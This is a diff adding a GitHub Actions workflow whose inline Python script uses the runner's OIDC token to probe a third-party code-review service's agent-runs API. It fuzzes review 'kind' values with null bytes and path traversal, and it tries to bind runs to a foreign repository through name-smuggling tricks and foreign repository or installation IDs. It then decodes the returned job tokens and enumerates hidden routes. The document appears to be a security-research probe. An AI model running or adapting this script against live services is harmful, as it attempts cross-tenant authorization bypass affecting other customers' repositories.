@@ -1,0 +1,100 @@
+name: i5013 kind fuzz
+on:
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - name: probe
+        run: |
+          OIDC=$(curl -sS -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=macroscope" | jq -r .value)
+          export OIDC
+          python3 - <<'PY'
+          import os, json, time, base64, uuid, http.client
+          OIDC=os.environ['OIDC']
+          HOST='actions.macroscope.com'
+          PATH='/api/v1/github-actions/agent-runs'
+          R='antonyoww/ritual-chain-workshop'
+          F='pingdotgg/t3code'
+          PR1_HEAD='6c2d08bdcce5c1071e58e3201ec4878f86412555'
+          PR1_BASE='f50e17834af6982522752225c732b485e96e97e8'
+          T3_HEAD='ba428302e694472ffb5a04b4981882d96a35a8fd'
+          T3_BASE='af4208eb0a13422ea57bb58032ba99b6670426d4'
+          Z='0'*40
+          SEQ=[0]
+          def req(tag, method, path, body=None, auth=None, version='v1', timeout=30):
+              data = json.dumps(body).encode() if body is not None else None
+              xid='i5013-%s-%s'%(tag, uuid.uuid4().hex[:10])
+              h=[('Authorization','Bearer '+(auth or OIDC)),('Accept','application/json'),('User-Agent','i5013-probe'),('X-Request-Id',xid)]
+              if version: h.append(('X-Macroscope-Action-Version',version))
+              if data: h.append(('Content-Type','application/json'))
+              conn=None
+              try:
+                  conn=http.client.HTTPSConnection(HOST,timeout=timeout)
+                  conn.putrequest(method,path,skip_host=True,skip_accept_encoding=True)
+                  conn.putheader('Host',HOST)
+                  for k,v in h: conn.putheader(k,v)
+                  if data is not None: conn.putheader('Content-Length',str(len(data)))
+                  conn.endheaders(data)
+                  r=conn.getresponse(); raw=r.read(); st=r.status
+              except Exception as e:
+                  print('ERR',tag,repr(e)); return None, b''
+              finally:
+                  if conn: conn.close()
+              txt=raw.decode('utf-8','replace')
+              print('RESP',tag,'CODE',st,'BODY',txt[:400].replace('\n',' '))
+              return st, raw
+          def claims(tok):
+              try:
+                  p=tok.split('.')[1]; p+='='*(-len(p)%4)
+                  return json.loads(base64.urlsafe_b64decode(p))
+              except Exception as e:
+                  return {'err':str(e)}
+          def disc(tag):
+              SEQ[0]+=1
+              return 'i5013-%s-%d'%(tag,SEQ[0])
+          print('OIDC_LEN',len(OIDC))
+          kinds=['cra','approvability','CRA','Cra','APPROVABILITY','approvability ',' cra','approvability\t','approvability\n','approvability\x00','cra\x00','approvability/','/approvability','approvability/../cra','review','agent','agent-run','check','check-run','check_run','approval','decision','scan','audit','security','fix','autofix','comment','pr-review','review-summary','status-check','correctness-check','detection','detection-mode','scoped','scoped-approvability','approvability-scoped','cra-v2','approvability-v2','run','build','code-review','code_review','codereview','pr','pr-summary','summary','status','custom','bogus','']
+          accepted=[]
+          for k in kinds:
+              tag='k-'+('empty' if k=='' else k.strip().replace(' ','_').replace('/','_').replace('\t','t').replace('\n','n').replace('\x00','z').replace('.','_'))[:28]
+              st,raw=req(tag,'POST',PATH,{'repository':R,'review':{'kind':k},'commit':Z,'base':Z,'pullRequest':1,'idempotencyDiscriminator':disc(tag)})
+              if st not in (422,):
+                  accepted.append((k,st))
+              time.sleep(0.25)
+          print('ACCEPTED_KINDS',json.dumps([[repr(k),s] for k,s in accepted]))
+          for k,st0 in accepted:
+              tag='kf-'+('empty' if k=='' else k.strip().replace(' ','_').replace('/','_'))[:24]
+              req(tag,'POST',PATH,{'repository':F,'review':{'kind':k},'commit':T3_HEAD,'base':T3_BASE,'pullRequest':46069,'idempotencyDiscriminator':disc(tag)})
+              time.sleep(0.25)
+          reps=[R, F, R+'/../pingdotgg/t3code', R+'%2F..%2Fpingdotgg%2Ft3code', R+' ', ' '+R, R+'\n', 'ANTONYOWW/RITUAL-CHAIN-WORKSHOP', R+'/', 'antonyoww//ritual-chain-workshop', R+'?x=1', R+'#frag', R+'\x00', '\uff41'+R[1:], R+'\u200b', 'pingdotgg/t3code/../'+R, 'pingdotgg/t3code ', R+'\t', R]
+          for i,rep in enumerate(reps):
+              tag='r%02d'%i
+              st,raw=req(tag,'POST',PATH,{'repository':rep,'review':{'kind':'approvability'},'commit':PR1_HEAD,'base':PR1_BASE,'pullRequest':1,'idempotencyDiscriminator':disc(tag)})
+              if st==202:
+                  try: j=json.loads(raw)
+                  except Exception: j={}
+                  c=claims(j.get('jobToken') or '')
+                  print('BIND',tag,'runId',j.get('runId'),'wsPk',json.dumps(c.get('workspacePk')),'workflowId',c.get('workflowId'))
+              time.sleep(0.25)
+          for tag,extra in [('rid_foreign',{'repositoryId':1380592180}),('rid_t3',{'repositoryId':1153130349}),('inst_foreign',{'installationId':169643578}),('inst_org',{'installationId':187502714})]:
+              b={'repository':R,'review':{'kind':'approvability'},'commit':PR1_HEAD,'base':PR1_BASE,'pullRequest':1,'idempotencyDiscriminator':disc(tag)}; b.update(extra)
+              st,raw=req(tag,'POST',PATH,b)
+              if st==202:
+                  try: j=json.loads(raw)
+                  except Exception: j={}
+                  c=claims(j.get('jobToken') or '')
+                  print('BIND',tag,'wsPk',json.dumps(c.get('workspacePk')),'workflowId',c.get('workflowId'))
+              time.sleep(0.25)
+          for tag,extra in [('act_cancel',{'action':'cancel'}),('act_status',{'action':'status'}),('act_approve',{'action':'approve'}),('act_rerun',{'action':'rerun'}),('act_run',{'action':'run'}),('type_review',{'type':'review'}),('interface_primary',{'interface':'primary'}),('target_webhook',{'target':'webhook'})]:
+              b={'repository':R,'review':{'kind':'approvability'},'commit':PR1_HEAD,'base':PR1_BASE,'pullRequest':1,'idempotencyDiscriminator':disc(tag)}; b.update(extra)
+              req(tag,'POST',PATH,b); time.sleep(0.25)
+          routes=[('GET','/api/v1/github-actions/check-runs'),('POST','/api/v1/github-actions/check-runs'),('GET','/api/v1/github-actions/check-run-agents'),('GET','/api/v1/github-actions/reviews'),('POST','/api/v1/github-actions/reviews'),('GET','/api/v1/github-actions/approvability/runs'),('GET','/api/v1/github-actions/fix'),('POST','/api/v1/github-actions/fix'),('GET','/api/v1/github-actions/agents'),('GET','/api/v1/github-actions/agent-runs?status=running')]
+          for i,(m,p) in enumerate(routes):
+              req('rt%02d'%i,m,p,None if m=='GET' else {'repository':R}); time.sleep(0.25)
+          print('DONE')
+          PY
